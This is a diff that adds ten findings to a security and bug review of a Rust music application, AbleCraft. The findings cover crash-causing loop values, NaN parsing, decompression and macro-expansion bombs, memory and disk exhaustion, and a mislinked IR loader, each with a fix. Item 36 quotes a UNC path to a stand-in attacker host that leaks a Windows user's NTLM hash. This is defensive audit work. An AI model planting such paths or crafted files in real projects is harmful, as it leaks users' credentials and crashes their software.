@@ -57,6 +57,16 @@ Status is one of **Open**, **Fixed, not yet verified** and **Verified**.
 | 28 | Interface | Medium | A clip with a huge length freezes the window | Open | 2026-12-03 13:18 | | |
 | 33 | Interface | Low | Settings > MCP can crash on a hand-edited token | Open | 2026-12-03 13:18 | | |
 | 3 | Files | Medium | A compressed Set or preset can unpack to any size (gzip bomb) | Open | 2026-12-03 02:32 | | |
+| 34 | Files | High | Opening a Set or preset with bad loop values crashes AbleCraft | Open | 2026-12-03 13:23 | | |
+| 36 | Files | High | On Windows, a Set or SFZ can make AbleCraft send your sign-in to another computer | Open | 2026-12-03 13:23 | | |
+| 35 | Files | Medium | A Set can load with a NaN tempo, volume or setting | Open | 2026-12-03 13:23 | | |
+| 37 | Files | Medium | A small Set can use up all memory through its track and scene counts | Open | 2026-12-03 13:23 | | |
+| 38 | Files | Medium | A small SFZ can hang AbleCraft or use up its memory | Open | 2026-12-03 13:23 | | |
+| 39 | Files | Medium | A Set with many missing samples can freeze AbleCraft while it opens | Open | 2026-12-03 13:23 | | |
+| 40 | Files | Medium | Load IR on a return or main track always fails | Open | 2026-12-03 13:23 | | |
+| 41 | Files | Medium | Loading a second SoundFont can replace the samples a saved Set uses | Open | 2026-12-03 13:23 | | |
+| 42 | Files | Low | A hostile SoundFont can fill the disk | Open | 2026-12-03 13:23 | | |
+| 43 | Files | Low | Separate Stems on a long file can run out of memory | Open | 2026-12-03 13:23 | | |
 | 12 | Build and release | High | Recording is silent in the macOS builds | Fixed, not yet verified | 2026-12-03 11:50 | 2026-12-03 11:55 | |
 | 13 | Build and release | Medium | A release mixes builds from different commits | Fixed, not yet verified | 2026-12-03 11:50 | 2026-12-03 11:55 | |
 | 11 | Build and release | Medium | A second macOS workflow builds every push twice | Fixed, not yet verified | 2026-12-03 11:50 | 2026-12-03 11:55 | |
@@ -403,7 +413,7 @@ preferences file panics when byte 8 falls inside a character, as Settings > MCP 
 
 - **Status:** Open
 - **Found:** 2026-12-03 02:32 UTC, commit `735e2e3`
-- **Re-checked:** 2026-12-03 11:50 UTC, still present
+- **Re-checked:** 2026-12-03 13:23 UTC, still present (part 3 of the full review)
 
 `src/library.rs:115` (`read_maybe_gz`, used for `.als` Sets and `.adg`/`.adv` presets): the gzip
 stream is unpacked with `read_to_string` and no limit. A small file (a few MB) built to unpack to
@@ -412,6 +422,138 @@ files downloaded from anywhere.
 
 **Fix:** `GzDecoder::new(&raw[..]).take(LIMIT + 1).read_to_string(...)` with a limit such as
 512 MB, and return "too big to open" when more than `LIMIT` bytes come out.
+
+### - [ ] 34. Opening a Set or preset with bad loop values crashes AbleCraft (High)
+
+- **Status:** Open
+- **Found:** 2026-12-03 13:23 UTC, commit `98281ca` (part 3 of the full `src/` review)
+
+`src/als.rs:1071` (`read_clip`): `c.start_marker = (...).clamp(0.0, c.length - 0.0625)` panics when
+the upper bound is below 0 or NaN, and the loop values come from the file unchecked. A MidiClip with
+`<LoopStart Value="-1e308"/>` and no LoopEnd gives a length of 0 and `clamp(0.0, -0.0625)` panics
+("min > max"); `Value="-inf"` gives a NaN length and panics too. A downloaded `.als` takes
+AbleCraft down, against the never-crash rule.
+
+**Fix:** drop loop and marker values that are not finite or out of range (say beyond ±1e6 beats)
+before the arithmetic, and use `.max(0.0).min(hi.max(0.0))` instead of `clamp`, which can never
+panic. Add a test that opens such a clip.
+
+### - [ ] 35. A Set can load with a NaN tempo, volume or setting (Medium)
+
+- **Status:** Open
+- **Found:** 2026-12-03 13:23 UTC, commit `98281ca`
+
+`src/als.rs:487`: Rust's number parser accepts "NaN" and "inf", and `clamp` passes NaN straight
+through. The tempo (`:487`), track volume, pan and sends (`:580`–`:589`), chain volume and pan
+(`:729`–`:731`), device settings in `apply_settings` (`:912`) and automation values
+(`AutoConv::norm`) are only clamped, and `Song::fix` does not repair them. A NaN tempo makes every
+beat-to-sample conversion NaN (and leads into #34's panic); a NaN volume carries through the mix to
+the main output.
+
+**Fix:** parse numbers through one helper that refuses values that are not finite
+(`.filter(|v| v.is_finite())`) before clamping.
+
+### - [ ] 36. On Windows, a Set or SFZ can make AbleCraft send your sign-in to another computer (High)
+
+- **Status:** Open
+- **Found:** 2026-12-03 13:23 UTC, commit `98281ca`
+
+`src/library.rs:163` (`locate_sample`) calls `is_file()` on whatever absolute `FileRef/Path` a Set
+or preset names, and `src/sfz.rs:240` does the same with `dir.join(sample)`. A network path such as
+`\\attacker.example\s\kick.wav` makes Windows connect to that computer and send the user's NTLM
+sign-in hash, and the window also stalls until the network times out.
+
+**Fix:** before touching the file system, refuse network (UNC) paths, `\\?\` and `\\.\` device
+paths, and absolute paths on a network drive; for relative paths, refuse `..` steps that lead out of
+the Set's folder.
+
+### - [ ] 37. A small Set can use up all memory through its track and scene counts (Medium)
+
+- **Status:** Open
+- **Found:** 2026-12-03 13:23 UTC, commit `98281ca`
+
+`src/als.rs:531`: nothing limits the number of scenes or tracks, and every track's slots are
+resized to the largest count (`t.slots.resize(rows, None)` at `:673`, and again in `Song::fix`), so
+memory grows as tracks × scenes. A few MB of gzip that unpacks to 200,000 scenes and 2,000 tracks is
+400 million clip slots, hundreds of GB.
+
+**Fix:** cap scenes and tracks while parsing (for example 1,000 each) and refuse the Set past that.
+Do it together with #3.
+
+### - [ ] 38. A small SFZ can hang AbleCraft or use up its memory (Medium)
+
+- **Status:** Open
+- **Found:** 2026-12-03 13:23 UTC, commit `98281ca`
+
+`src/sfz.rs:143`: `#define` replacements run one after another over the whole text, with no limit on
+how many there are or how far the text grows, and a define's value can name another define. 26
+defines that each double the next, plus 10,000 uses, grow the text to about 2^26 × 10 KB; 100,000
+defines over a 10 MB file is about 10^12 byte operations, a frozen window.
+
+**Fix:** read at most 256 defines, replace in one pass, and stop with an error once the text grows
+past a fixed size (a multiple of the original, or a fixed number of MB).
+
+### - [ ] 39. A Set with many missing samples can freeze AbleCraft while it opens (Medium)
+
+- **Status:** Open
+- **Found:** 2026-12-03 13:23 UTC, commit `98281ca`
+
+`src/library.rs:167` (`locate_sample`): for each sample not found where the file says, it walks the
+Set's folder and every Places folder four levels deep (up to 20,000 entries each), with nothing
+cached between samples. 5,000 missing samples and a 100,000-file library is about 500 million
+directory entries. `rack_pads` also calls `Prefs::load()` every time it runs (`:191`).
+
+**Fix:** walk the folders once per load into a lowercase name → path map and look each sample up in
+it, with an overall limit on entries or time; load the preferences once.
+
+### - [ ] 40. Load IR on a return or main track always fails (Medium)
+
+- **Status:** Open
+- **Found:** 2026-12-03 13:23 UTC, commit `98281ca`
+
+`src/filedlg.rs:63`: `edit_device` only searches `self.song.tracks`, not the returns or the main
+track. Load IR... on a Convolution Reverb on Return A (the usual place for one) never sets the IR,
+and the status line wrongly says "The device was removed before its file was chosen".
+
+**Fix:** search `self.song.all_tracks_mut()`, or chain the returns and main track onto the loop.
+
+### - [ ] 41. Loading a second SoundFont can replace the samples a saved Set uses (Medium)
+
+- **Status:** Open
+- **Found:** 2026-12-03 13:23 UTC, commit `98281ca`
+
+`src/sf2.rs:28`: extracted samples go to `SoundFonts/<cleaned file name>/<preset> <start>-<end>.wav`.
+Two different `.sf2` files with the same name (or names that clean to the same thing, "Piano?" and
+"Piano_") write over each other's samples, and so do two regions with the same span at different
+sample rates (the rate is in the key but not the file name). Reopening the first Set then plays the
+other font's audio, with nothing to say so.
+
+**Fix:** name the folder after a hash of the `.sf2`'s contents (or its path) plus its name, put the
+rate in the file name, and skip the write when an identical file is already there.
+
+### - [ ] 42. A hostile SoundFont can fill the disk (Low)
+
+- **Status:** Open
+- **Found:** 2026-12-03 13:23 UTC, commit `98281ca`
+
+`src/sf2.rs:50`: each of up to 512 regions writes its stretch of the sample pool as its own 32-bit
+float WAV (twice the size of the 16-bit pool), and nothing limits the total. A 100 MB `.sf2` whose
+512 regions each cover nearly the whole pool writes about 100 GB.
+
+**Fix:** limit the bytes written per font (a small multiple of the pool) and stop with a note past
+it; better, write each sample's whole stretch once and give zones offsets into it.
+
+### - [ ] 43. Separate Stems on a long file can run out of memory (Low)
+
+- **Status:** Open
+- **Found:** 2026-12-03 13:23 UTC, commit `98281ca`
+
+`src/stems.rs:82` (`separate`) keeps two complex spectrograms, three magnitude grids and eight
+complex stem spectra for the whole file at once. A 60-minute stereo 48 kHz recording needs about
+32 GB, so AbleCraft is killed and unsaved work is lost.
+
+**Fix:** refuse clips past a set length, or process in overlapping chunks: the medians only look
+±8 frames ahead, so masks and inverse transforms can run block by block.
 
 ## Build and release
 
